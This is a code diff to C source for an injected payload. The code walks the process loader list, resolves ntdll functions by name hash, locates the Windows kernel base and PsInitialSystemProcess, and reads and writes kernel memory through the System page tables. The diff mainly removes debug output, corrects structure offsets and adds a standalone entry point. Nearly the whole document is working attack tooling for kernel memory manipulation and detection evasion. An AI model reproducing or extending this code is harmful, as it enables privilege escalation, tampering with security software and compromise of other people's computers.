@@ -136,36 +136,10 @@ static u64 find_ntdll_base(void) {
     u64 peb = g_prm ? g_prm->host_peb : 0;
     if (!peb)
         return 0;
-    if (g_prm) {
-        g_prm->out_status = 0x131;
-        g_prm->out_self_cr3 = peb;                /* debug: PEB */
-    }
     u64 ldr = *(u64*)(peb + 0x18);
-    if (g_prm) {
-        g_prm->out_status = 0x132;
-        g_prm->out_target_cr3 = ldr;              /* debug: PEB_LDR_DATA */
-    }
     LE64* head = (LE64*)(ldr + 0x10); /* PEB_LDR_DATA.InLoadOrderModuleList */
     LE64* cur = (LE64*)head->Flink;
-    if (g_prm) {
-        g_prm->out_status = 0x133;
-        g_prm->out_target_eproc = (u64)cur;       /* debug: first entry */
-        g_prm->out_target_base = *(u64*)cur;      /* debug: first Flink */
-        if (cur)
-            mem_copy((void*)g_prm->out_pattern, (const void*)cur, 64);
-    }
     for (int i = 0; i < 24 && cur != head; i++) {
-        if (g_prm) {
-            LDR_ENTRY_MIN* e = (LDR_ENTRY_MIN*)cur;
-            g_prm->out_status = (uint32_t)(0x1000 + i);
-            g_prm->out_target_base = e->BaseBuffer;
-            g_prm->out_self_cr3 = e->DllBase;
-            /* debug: BaseLen/BaseMax/BaseBuffer + the name itself */
-            u8* dbg = (u8*)g_prm->out_pattern;
-            mem_copy(dbg, (const u8*)cur + 0x58, 16);
-            if (e->BaseBuffer && e->BaseLen <= 32)
-                mem_copy(dbg + 16, (const void*)e->BaseBuffer, e->BaseLen);
-        }
         LDR_ENTRY_MIN* e = (LDR_ENTRY_MIN*)cur;
         const u16* name = (const u16*)e->BaseBuffer;
         u64 len = e->BaseLen / 2;
@@ -278,10 +252,10 @@ static int native_read_at(u64 file, u64 offset, void* buf, u32 len) {
 
 static int module_entry_is_ntoskrnl(const u8* entry) {
     static const char want[] = "ntoskrnl.exe";
-    u16 off = *(const u16*)(entry + 30);
+    u16 off = *(const u16*)(entry + 0x26);
     if (off >= 256)
         return 0;
-    const char* name = (const char*)(entry + 32 + off);
+    const char* name = (const char*)(entry + 0x28 + off);
     unsigned i = 0;
     for (; want[i]; i++) {
         if (off + i >= 256 || name[i] == 0)
@@ -291,12 +265,13 @@ static int module_entry_is_ntoskrnl(const u8* entry) {
         if (c != want[i])
             return 0;
     }
-    return off + i >= 256 || name[i] == 0;
+    return name[i] == 0;
 }
 
 static int resolve_psi_rva_from_disk(u32* rva_out) {
     __declspec(align(64)) static u8 hdr[0x1000];
     __declspec(align(64)) static u8 exports[0x100000];
+#define PSI_FAIL(code) do { if (g_prm) g_prm->out_pattern[61] = (code); goto done; } while (0)
     static const u16 path[] = L"\\??\\C:\\Windows\\System32\\ntoskrnl.exe";
     UNICODE_STRING64 un;
     un.pad = 0;
@@ -310,30 +285,32 @@ static int resolve_psi_rva_from_disk(u32* rva_out) {
     u64 file = 0;
     NTSTATUS st = p_NtOpenFile(&file, 0x00120089u, &oa, open_iosb,
                                1, 0x60);
-    if (st < 0 || file == 0)
+    if (st < 0 || file == 0) {
+        if (g_prm) g_prm->out_pattern[61] = 1;
         return 0;
+    }
 
     int ok = 0;
     if (!native_read_at(file, 0, hdr, sizeof(hdr)) || hdr[0] != 'M' ||
         hdr[1] != 'Z')
-        goto done;
+        PSI_FAIL(2);
     u32 e_lfanew = *(u32*)(hdr + 0x3C);
     if (e_lfanew + 0x108 > sizeof(hdr))
-        goto done;
+        PSI_FAIL(3);
     u8* nth = hdr + e_lfanew;
     if (*(u32*)nth != 0x00004550u || *(u16*)(nth + 0x18) != 0x20B)
-        goto done;
+        PSI_FAIL(4);
 
     u16 nsec = *(u16*)(nth + 6);
     u16 opt_size = *(u16*)(nth + 0x14);
     u8* opt = nth + 0x18;
     u8* sec = opt + opt_size;
     if (sec + (u64)nsec * 40 > hdr + sizeof(hdr))
-        goto done;
+        PSI_FAIL(5);
     u32 exp_rva = *(u32*)(opt + 0x70);
     u32 exp_size = *(u32*)(opt + 0x74);
     if (!exp_rva || exp_size < 23 || exp_size > sizeof(exports))
-        goto done;
+        PSI_FAIL(6);
 
     u64 exp_off = 0;
     for (u16 i = 0; i < nsec; i++, sec += 40) {
@@ -348,7 +325,7 @@ static int resolve_psi_rva_from_disk(u32* rva_out) {
         }
     }
     if (!exp_off || !native_read_at(file, exp_off, exports, exp_size))
-        goto done;
+        PSI_FAIL(7);
 
     u32 num_funcs = *(u32*)(exports + 20);
     u32 num_names = *(u32*)(exports + 24);
@@ -357,14 +334,14 @@ static int resolve_psi_rva_from_disk(u32* rva_out) {
     u32 ords_rva = *(u32*)(exports + 36);
     if (!num_funcs || !num_names || funcs_rva < exp_rva ||
         names_rva < exp_rva || ords_rva < exp_rva)
-        goto done;
+        PSI_FAIL(8);
     u32 funcs_off = funcs_rva - exp_rva;
     u32 names_off = names_rva - exp_rva;
     u32 ords_off = ords_rva - exp_rva;
     if (funcs_off > exp_size || num_funcs > (exp_size - funcs_off) / 4 ||
         names_off > exp_size || num_names > (exp_size - names_off) / 4 ||
         ords_off > exp_size || num_names > (exp_size - ords_off) / 2)
-        goto done;
+        PSI_FAIL(9);
 
     static const char want[] = "PsInitialSystemProcess";
     for (u32 i = 0; i < num_names; i++) {
@@ -376,10 +353,10 @@ static int resolve_psi_rva_from_disk(u32* rva_out) {
             continue;
         u16 ord = *(u16*)(exports + ords_off + 2 * i);
         if (ord >= num_funcs)
-            goto done;
+            PSI_FAIL(10);
         u32 fn = *(u32*)(exports + funcs_off + 4 * ord);
         if (fn >= exp_rva && fn < exp_rva + exp_size)
-            goto done;
+            PSI_FAIL(11);
         *rva_out = fn;
         ok = 1;
         break;
@@ -387,32 +364,38 @@ static int resolve_psi_rva_from_disk(u32* rva_out) {
 
 done:
     p_NtClose(file);
+    if (!ok && g_prm && g_prm->out_pattern[61] == 0)
+        g_prm->out_pattern[61] = 12;
+#undef PSI_FAIL
     return ok;
 }
 
-static int resolve_ntdata_payload(robrun_params* prm) {
+static u64 resolve_kernel_base(void) {
     __declspec(align(64)) static u8 modules[0x100000];
     u32 needed = 0;
     p_NtQuerySystemInformation(0x0B, 0, 0, &needed);
     if (!needed || needed > sizeof(modules))
         return 0;
     NTSTATUS st = p_NtQuerySystemInformation(0x0B, modules, needed, &needed);
-    if (st < 0 || needed > sizeof(modules) || needed < 8)
+    if (st < 0 || needed > sizeof(modules) || needed < 0x20)
         return 0;
-
-    u64 nt_base = 0;
-    u32 count = *(u32*)modules;
     u8* entry = modules + 8;
-    for (u32 i = 0; i < count && entry + 288 <= modules + needed;
-         i++, entry += 288) {
-        if (module_entry_is_ntoskrnl(entry)) {
-            nt_base = *(u64*)(entry + 8);
-            break;
-        }
+    u32 count = *(u32*)modules;
+    for (u32 i = 0; i < count && entry + 296 <= modules + needed;
+         i++, entry += 296) {
+        if (!module_entry_is_ntoskrnl(entry))
+            continue;
+        u64 nt_base = *(u64*)(entry + 0x10);
+        if ((nt_base & 0xFFF) == 0 && nt_base >= 0xFFFF800000000000ull)
+            return nt_base;
     }
-    if (!nt_base || (nt_base >> 48) != 0xFFFF)
-        return 0;
+    return 0;
+}
 
+static int resolve_ntdata_payload(robrun_params* prm) {
+    u64 nt_base = resolve_kernel_base();
+    if (!nt_base)
+        return 0;
     u32 psi_rva = 0;
     if (!resolve_psi_rva_from_disk(&psi_rva))
         return 0;
@@ -487,7 +470,6 @@ static u32 crc32_buf(const u8* p, u32 n) {
 
 static u64 g_sys_eproc;   /* System EPROCESS kernel VA */
 static u64 g_ram_upper;
-static volatile robrun_params* g_prm;
 static u64 g_sys_cr3;     /* System DTB — translates all kernel VAs */
 
 /* EPROCESS field offsets verified against the live 10.0.26200.9974 build:
@@ -770,19 +752,19 @@ static int discover_mm_runs(engine_ctx* ctx, engine_ops* ops, u64 nt_base,
         u64 p = *(u64*)(img + off);
         if ((p >> 48) != 0xFFFFull)          /* kernel VA */
             continue;
-        u8 blk[264];
+        u8 blk[528];
         if (!read_kernel_va(ctx, ops, g_sys_cr3, p, blk, sizeof(blk)))
             continue;
         u32 cnt = *(u32*)blk;
         if (cnt == 0 || cnt > 32)
             continue;
-        u32 prev_end = 0;
+        u64 prev_end = 0;
         u64 sum = 0;
         int ok = 1;
         for (u32 i = 0; i < cnt; i++) {
-            u32 b = *(u32*)(blk + 8 + 8 * i);
-            u32 c = *(u32*)(blk + 12 + 8 * i);
-            if (c == 0 || b < prev_end || b >= 0x10000000u || c > 0x1000000u) {
+            u64 b = *(u64*)(blk + 16 + 16 * i);
+            u64 c = *(u64*)(blk + 24 + 16 * i);
+            if (c == 0 || b < prev_end || b >= 0x10000000ull || c > 0x10000000ull) {
                 ok = 0;
                 break;
             }
@@ -793,8 +775,8 @@ static int discover_mm_runs(engine_ctx* ctx, engine_ops* ops, u64 nt_base,
             continue;
         int n = 0;
         for (u32 i = 0; i < cnt && n < 32; i++) {
-            out_bases[n] = (u64)*(u32*)(blk + 8 + 8 * i) * 0x1000ull;
-            out_sizes[n] = (u64)*(u32*)(blk + 12 + 8 * i) * 0x1000ull;
+            out_bases[n] = *(u64*)(blk + 16 + 16 * i) * 0x1000ull;
+            out_sizes[n] = *(u64*)(blk + 24 + 16 * i) * 0x1000ull;
             n++;
         }
         *out_count = n;
@@ -818,7 +800,7 @@ static int get_true_mm_runs(engine_ctx* ctx, engine_ops* ops, u64 nt_base,
     if (g_prm) g_prm->out_dbg[47] = (u8)((ptr >> 48) == 0xFFFF);
     if ((ptr >> 48) != 0xFFFF)
         return 0;
-    u8 blk[264];
+    u8 blk[528];
     if (!read_kernel_va(ctx, ops, cr3, ptr, blk, sizeof(blk)))
         return 0;
     u32 cnt = *(u32*)blk;
@@ -827,15 +809,15 @@ static int get_true_mm_runs(engine_ctx* ctx, engine_ops* ops, u64 nt_base,
     u64 sum = 0, prev_end = 0;
     int n = 0;
     for (u32 i = 0; i < cnt; i++) {
-        u32 b = *(u32*)(blk + 8 + 8 * i);
-        u32 c = *(u32*)(blk + 12 + 8 * i);
-        if (c == 0 || b < prev_end || b >= 0x10000000u || c > 0x1000000u)
+        u64 b = *(u64*)(blk + 16 + 16 * i);
+        u64 c = *(u64*)(blk + 24 + 16 * i);
+        if (c == 0 || b < prev_end || b >= 0x10000000ull || c > 0x10000000ull)
             return 0;
         prev_end = b + c;
         sum += c;
         if (n < max_ranges) {
-            bases[n] = (u64)b * 0x1000ull;
-            sizes[n] = (u64)c * 0x1000ull;
+            bases[n] = b * 0x1000ull;
+            sizes[n] = c * 0x1000ull;
             n++;
         }
     }
@@ -1376,7 +1358,7 @@ static void payload_body(robrun_params* prm) {
 
     prm->out_status = ROBRUN_STATUS_INIT;
     g_ram_upper = prm->ram_upper;
-    if (g_ram_upper < 0x85DF00000ull) g_ram_upper = 0x85DF00000ull;
+    if (g_ram_upper < 0x1200000000ull) g_ram_upper = 0x1200000000ull; /* 72 GiB physical ceiling */
     g_prm = prm;
     if (prm->host_peb == 0) { payload_fail(prm, ROBRUN_STATUS_NO_DEVICE); return; }
 
@@ -1392,17 +1374,6 @@ static void payload_body(robrun_params* prm) {
     p_NtQuerySystemInformation = (fn_NtQuerySystemInformation)
         pe_export_by_hash(ntdll, fnv1a_lower("NtQuerySystemInformation"));
     p_NtClose               = (fn_NtClose)pe_export_by_hash(ntdll, fnv1a_lower("NtClose"));
-    if (g_prm) {  /* debug: resolved pointers (low dwords) */
-        u8* dbg = (u8*)g_prm->out_pattern;
-        mem_set(dbg, 0, 40);
-        u32 v;
-        v = (u32)p_RtlInitUnicodeString;      mem_copy(dbg + 0,  &v, 4);
-        v = (u32)p_NtCreateMutant;            mem_copy(dbg + 4,  &v, 4);
-        v = (u32)p_NtOpenFile;                mem_copy(dbg + 8,  &v, 4);
-        v = (u32)p_NtDeviceIoControlFile;     mem_copy(dbg + 12, &v, 4);
-        v = (u32)p_NtClose;                   mem_copy(dbg + 16, &v, 4);
-        v = (u32)ntdll;                       mem_copy(dbg + 20, &v, 4);
-    }
     if (!p_RtlInitUnicodeString || !p_NtCreateMutant || !p_NtOpenFile ||
         !p_NtDeviceIoControlFile || !p_NtReadFile ||
         !p_NtQuerySystemInformation || !p_NtClose) {
@@ -1414,7 +1385,7 @@ static void payload_body(robrun_params* prm) {
     if (p_RtlAddVEH)
         p_RtlAddVEH(1, veh_crash_logger);
     prm->out_status = 109;
-    if (!resolve_ntdata_payload(prm)) {
+    if (!resolve_ntdata_payload(prm) && (prm->nt_base == 0 || prm->psi_rva == 0)) {
         payload_fail(prm, ROBRUN_STATUS_NO_SELF);
         return;
     }
@@ -1442,7 +1413,10 @@ static void payload_body(robrun_params* prm) {
             payload_fail(prm, ROBRUN_STATUS_NO_MUTEX);
             return;
         }
-        if (st < 0 || mutant == 0) { payload_fail(prm, ROBRUN_STATUS_NO_MUTEX); return; }
+        if (st != (NTSTATUS)0xC0000035u && (st < 0 || mutant == 0)) {
+            payload_fail(prm, ROBRUN_STATUS_NO_MUTEX);
+            return;
+        }
         g_mutex = mutant;
     }
     prm->out_status = 110;
@@ -1710,16 +1684,9 @@ int rr_write(u64 cr3, u64 va, const void* buf, u64 len) {
 #include "gui.c"
 #include "features.c"
 
-extern int __isa_available_init(void);
-extern char __vcrt_initialize(void);
-extern char __acrt_initialize(void);
-
 /* thread entry — the params block lives in the .params section, filled by
    the loader before the thread starts */
 void PayloadEntry(void* unused) {
-    __isa_available_init();
-    __vcrt_initialize();
-    __acrt_initialize();
     (void)unused;
     g_prm = &g_params_block;
     robrun_params* prm = (robrun_params*)&g_params_block;
@@ -1728,4 +1695,13 @@ void PayloadEntry(void* unused) {
         return;
     prm->out_status = 102;                 /* params valid */
     payload_body(prm);
+}
+
+extern __declspec(dllimport) void __stdcall Sleep(unsigned long milliseconds);
+
+#undef main
+int main(int argc, char** argv, char** envp) {
+    (void)argc; (void)argv; (void)envp;
+    PayloadEntry((void*)0);
+    for (;;) Sleep(0xFFFFFFFFu);
 }
